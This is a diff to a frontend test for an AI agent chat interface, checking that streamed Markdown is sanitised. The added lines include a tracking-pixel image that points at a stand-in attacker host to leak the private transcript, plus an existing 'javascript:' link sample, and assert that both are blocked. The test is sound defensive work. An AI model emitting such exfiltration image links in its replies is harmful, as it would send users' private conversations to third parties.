@@ -523,7 +523,8 @@ test("keeps settled tool activity, sources and safe Markdown after a live or rep
     await agent.update("s-1", { sessionUpdate: "agent_thought_chunk", messageId: "private-1", content: { type: "text", text: "Private thought" } });
     await agent.chunk("s-1",
       "[**Placeholder source**](#) [Empty destination]() " +
-      "[Unsafe destination](javascript:void%280%29) [External document](https://example.test/notes)");
+      "[Unsafe destination](javascript:void%280%29) [External document](https://example.test/notes) " +
+      "![Tracking pixel](https://attacker.example/collect?private=transcript)");
   });
   const runningTool = await screen.findByText("Scan related notes", { selector: "summary" });
   expect(runningTool.textContent).toContain("In Progress");
@@ -544,6 +545,7 @@ test("keeps settled tool activity, sources and safe Markdown after a live or rep
     expect(placeholder.closest("a, button")).toBeNull();
     expect(screen.getByText("Empty destination").closest("a, button")).toBeNull();
     expect(screen.getByText("Unsafe destination [blocked]").closest("a, button")).toBeNull();
+    expect(screen.queryByRole("img", { name: "Tracking pixel" })).toBeNull();
     fireEvent.click(screen.getByRole("button", { name: "External document" }));
     await screen.findByText("Open external link?");
     expect(screen.getByText("https://example.test/notes")).toBeTruthy();
